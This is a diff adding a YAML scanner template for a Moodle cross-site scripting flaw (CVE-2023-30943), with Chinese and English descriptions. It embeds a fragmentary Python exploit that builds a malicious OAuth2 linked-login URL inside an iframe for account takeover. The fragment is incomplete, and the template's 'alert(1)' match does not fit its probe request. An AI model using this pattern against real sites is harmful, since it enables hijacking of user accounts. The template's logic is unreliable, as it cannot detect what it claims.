@@ -1,0 +1,121 @@
+Id:
+VulnIde: 'vuln-Tss-6065'
+Name: 'Moodle  安全特性绕过漏洞(CVE-2023-30943)'
+CVEId: 'CVE-2023-30943'
+PrivilegeVuln: 0
+Enabled: true
+Level: medium
+RequestConfigs:
+  - Method: GET
+    Url: '/auth/oauth2/confirm-linkedlogin.php?token={token}&userid={userid}&username={username}&issuerid={issuerid}&redirect={redirect}'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains
+    Content: |-
+      alert(1)
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-79'
+CvssScore: '6.5'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】Moodle  安全特性绕过漏洞(CVE-2023-30943)
+  
+  【复现要点（语料节选）】
+  %3Ch1%3EUTE-2023-30943（Moodle self-xss）%3C/h1%3E
+  %3Ch3%3E# 免责声明%3C/h3%3E
+  %3Cp%3E所有内容均按 “原样 ” 提供 ， 没有任何明示或暗示的保证。%3C/p%3E
+  %3Cp%3E作者不对因使用与本存储库相关的信息或软件而造成的任何直接或间接损害承担任何责任。%3C/p%3E
+  %3Cp%3E所有材料 ， 包括源代码 ， 仅供参考。使用此存储库中的代码由您自己承担风险。%3C/p%3E
+  %3Cbr%3E%3Cbr%3E%3Cbr%3E
+  import os
+  import re
+  import requests
+  
+  class CombinedExploit:
+      def execute_exploit(self):
+          # Exploit 1: Unauthenticated Arbitrary Folder Creation leading to Stored XSS
+          rev = "exploit_rev"
+          filepath = "exploit_filepath"
+          candidatefile = f"{CFG.localcachedir}/editor_tiny/{rev}/{filepathhash}"
+          os.makedirs(os.path.dirname(candidatefile), exist_ok=True)
+  
+          # Exploit 2: Self-XSS leading to Account Takeover
+          token = "malicious_token"
+          username = "attacker@gmail.com"
+          userid = "attacker_userid"
+          issuerid = "oauth_issuerid"
+          redirect = "http://moodle-domain/user/edit.php?id=11%231"
+          confirm_url = f"http://moodle-domain/auth/oauth2/confirm-linkedlogin.php?token={token}&userid={userid}&username={username}&issuerid={issuerid}&redirect={redirect}"
+          print(f"<iframe src='{confirm_url}'></iframe>")
+  
+          # Exploit 1: Continued
+  
+  【判定依据】payload 原样回显于响应即判定。
+  【语料来源】xsssql（xsssql/aid-11247）
+Solution: |-
+  对所有用户可控输出按上下文转义（HTML/属性/JS 编码）；富文本走服务端白名单净化；配置 CSP。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=111247
+  https://github.com/RubyCat1337/CVE-2023-30943
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Moodle  安全特性绕过漏洞(CVE-2023-30943)
+    Description: |
+      【语料描述】Moodle  安全特性绕过漏洞(CVE-2023-30943)
+      
+      【复现要点（语料节选）】
+      %3Ch1%3EUTE-2023-30943（Moodle self-xss）%3C/h1%3E
+      %3Ch3%3E# 免责声明%3C/h3%3E
+      %3Cp%3E所有内容均按 “原样 ” 提供 ， 没有任何明示或暗示的保证。%3C/p%3E
+      %3Cp%3E作者不对因使用与本存储库相关的信息或软件而造成的任何直接或间接损害承担任何责任。%3C/p%3E
+      %3Cp%3E所有材料 ， 包括源代码 ， 仅供参考。使用此存储库中的代码由您自己承担风险。%3C/p%3E
+      %3Cbr%3E%3Cbr%3E%3Cbr%3E
+      import os
+      import re
+      import requests
+      
+      class CombinedExploit:
+          def execute_exploit(self):
+              # Exploit 1: Unauthenticated Arbitrary Folder Creation leading to Stored XSS
+              rev = "exploit_rev"
+              filepath = "exploit_filepath"
+              candidatefile = f"{CFG.localcachedir}/editor_tiny/{rev}/{filepathhash}"
+              os.makedirs(os.path.dirname(candidatefile), exist_ok=True)
+      
+              # Exploit 2: Self-XSS leading to Account Takeover
+              token = "malicious_token"
+              username = "attacker@gmail.com"
+              userid = "attacker_userid"
+              issuerid = "oauth_issuerid"
+              redirect = "http://moodle-domain/user/edit.php?id=11%231"
+              confirm_url = f"http://moodle-domain/auth/oauth2/confirm-linkedlogin.php?token={token}&userid={userid}&username={username}&issuerid={issuerid}&redirect={redirect}"
+              print(f"<iframe src='{confirm_url}'></iframe>")
+      
+              # Exploit 1: Continued
+      
+      【判定依据】payload 原样回显于响应即判定。
+      【语料来源】xsssql（xsssql/aid-11247）
+    Solution: |
+      对所有用户可控输出按上下文转义（HTML/属性/JS 编码）；富文本走服务端白名单净化；配置 CSP。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Cross-Site Scripting (xsssql aid-11247)
+    Description: |
+      [Corpus] Cross-Site Scripting in the component described by the article (aid-11247). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Escape all user-controlled output by context (HTML/attribute/JS encoding); sanitize rich text with server-side allowlists; configure CSP.
+    AffectedProducts: ""
